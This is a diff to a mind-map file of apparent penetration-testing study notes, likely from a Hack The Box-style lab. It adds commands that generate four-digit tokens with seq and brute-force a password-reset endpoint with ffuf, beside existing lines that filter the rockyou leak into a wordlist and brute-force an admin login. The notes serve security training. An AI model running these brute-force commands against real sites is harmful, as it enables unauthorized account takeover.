@@ -1584,6 +1584,11 @@
 <node TEXT="awk &apos;length($0) &gt;= 10 &amp;&amp; /[a-z]/ &amp;&amp; /[A-Z]/ &amp;&amp; /[0-9]/&apos; /opt/useful/seclists/Passwords/Leaked-Databases/rockyou.txt &gt; custom_wordlist.txt" ID="ID_1826331665" CREATED="1798595996283" MODIFIED="1798595997181"/>
 <node TEXT="ffuf -w ./custom_wordlist.txt -u http://172.17.0.2/index.php -X POST -H &quot;Content-Type: application/x-www-form-urlencoded&quot; -d &quot;username=admin&amp;password=FUZZ&quot; -fr &quot;Invalid username&quot;" ID="ID_1555303195" CREATED="1798596026698" MODIFIED="1798596027408"/>
 </node>
+<node TEXT="Brute-Forcing Password Reset Tokens" ID="ID_340333654" CREATED="1798597501528" MODIFIED="1798597502537">
+<node TEXT="seq -w 0 9999 &gt; tokens.txt" ID="ID_17730723" CREATED="1798598192126" MODIFIED="1798598194005"/>
+<node TEXT="ffuf -w ./tokens.txt -u http://weak_reset.htb/reset_password.php?token=FUZZ -fr &quot;The provided token is invalid&quot;" ID="ID_246813830" CREATED="1798598206116" MODIFIED="1798598206925"/>
+</node>
+<node TEXT="Vulnerable Password Reset" ID="ID_1567849184" CREATED="1798619227809" MODIFIED="1798619229496"/>
 </node>
 </node>
 </map>
